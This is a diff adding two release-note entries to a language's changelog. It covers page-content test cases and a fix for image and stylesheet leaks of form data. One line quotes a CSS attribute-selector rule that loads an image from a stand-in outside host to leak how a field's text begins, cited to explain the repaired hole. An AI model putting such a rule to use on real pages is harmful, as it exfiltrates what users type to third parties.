@@ -48,6 +48,40 @@ This is the canonical version history for the language, compiler, Kit and runtim
 
 - A parameter with the name of a kind and the type of its key, as in `other line Line product product.Key`, gets the right message if the module does not import the store: `A002` with the command that adds it.
 
+## 0.3.0-dev.43
+
+- A program can say what a page has to contain. A case is an equation without parameters, as `finish = html.expect(site.one(boat), ["heading 1 Boat", "button Finish this task"])`, and `aivk judge` holds every case and applies its rules to the page of each. The new [guide](docs/guide/pages/cases-of-a-page.md) shows how to write one, `aivk teach --cases` is the lesson, and `examples/desk` and `examples/pages` have cases.
+
+  - Each line has a role and a name, as a screen reader announces them. One more space puts a line inside the one above. `text` finds whole words in any part, `item` a part of a list or a table with these words, and `no` says that nobody hears the line. The lines of one part are heard in their order, and a line with `no` holds for the whole part.
+
+  - `html.after_done` and `html.after_refused` give the page that a person gets after an act, with the words of `done` or `refused` and with what somebody typed.
+
+  - A case that does not hold is a finding with the new code `Y019`. It names the line and what a person hears in its place. Aiv refuses a line of the source that no page could have, such as `no buton Save`, and a line that the program builds makes its case fail then.
+
+- `html.heard(page)` gives what a person hears on a page as text. The module `aiv/html` reads the tree of a page itself now, and `aivk judge` and `aivk walk` take it from there. It is still [the tree of Chromium](docs/research/evidence.md#what-a-person-gets-from-a-page).
+
+- `aivk judge --tree` prints the lines that a case can have: one part in each line, without quotes, as `button Add` and not `button "Add"`. What a part is stands in a line inside it, such as `required`, `to /desk/` or `value 3`. The value of a control and the role `status` are new there. The field `trees` of `--json` has the same text, without a line break at the end.
+
+- `aivk build` and `aivk bundle` leave out a module that exports nothing and is not the entry. No other module could use it, and now the cases of a program are not in what runs.
+
+- A program with pages is packed faster, because the Kit compiles its own modules at the same time and `aiv/html` only once. `aivk check` of a program with pages takes 0.01 seconds longer.
+
+- The [roadmap](docs/research/roadmap.md#next-development-builds) says what the stable 0.3.0 waits for: security by default, a base on which the design of an application is written in Aiv, and then a complete audit of the language.
+
+## 0.3.0-dev.42
+
+A page shows only the images of its own site, unless the contract of the pages lists another one. So a program can no longer send a field, in the address of an image, to a site that the contract does not list. A listed site still learns whatever the program writes into the address. In 0.3.0-dev.40 and 0.3.0-dev.41 a program could send it to any site: a browser asks for an image as soon as somebody opens the page, and the other site got the address with everything that the program had written into it. A study of the security of Aiv found this on 27 December 2026, and a second leak through a stylesheet. AI agents wrote the repair. The agent that leads the security work read the whole change. It opened a page with such an image in a browser, with a second server as the other site. Built with 0.3.0-dev.40, the page sent the field to that server. Built with the repair, it sent nothing. Nobody outside the project has reviewed this version.
+
+- A page shows the images and icons of its own site, and of another site only if the contract of the pages lists it in `img`, as in `aivk form pages/sitemap img+=https://pictures.example`. The policy that the host sends with each page tells the browser so. It holds for an address that comes from data too.
+
+- `aivk check` refuses an image of another site in the source with `H008` and names both repairs: the file in `static/`, or the command that lists the site. `aivk judge` and `aivk walk` name an image of another site whose address comes from data. `aivk build` refuses one in a page that it writes as a file, because a host of files sends no policy.
+
+- A stylesheet names only files of `static/`: no other site, no `data:`, and nothing that the Kit cannot tell. A rule such as `input[value^="B"] { background: url("https://other.example/B.png") }` told another site how the text of a field begins. The Kit now reads a stylesheet as the tokens of CSS. Until now it looked for the letters `url(` and missed other spellings.
+
+- The host sends `X-DNS-Prefetch-Control`, which asks a browser not to look up the names of the sites in the links of a page before somebody presses one. Nobody has tried in a browser whether it obeys.
+
+- A project whose source holds the address of an image of another site no longer passes `aivk check`. Put the file in `static/`, or list the site in the contract, which takes `https://` addresses only. A stylesheet that takes a font or an image from another site is refused: put the file in `static/`.
+
 ## 0.3.0-dev.41
 
 A page is written with named parts, one chain on each line, so that no line ends in a run of closing brackets. A build writes the names and the rows by itself, and says what it rewrote. The Kit also helps with a bracket that is missing or wrong. The HTML of a page is the same as before. An AI agent wrote this version. The agent that leads the work wrote nested views by hand and read what a build made of them, and one AI reader that had not written the text read the guide once. Nobody outside the project has reviewed this version.
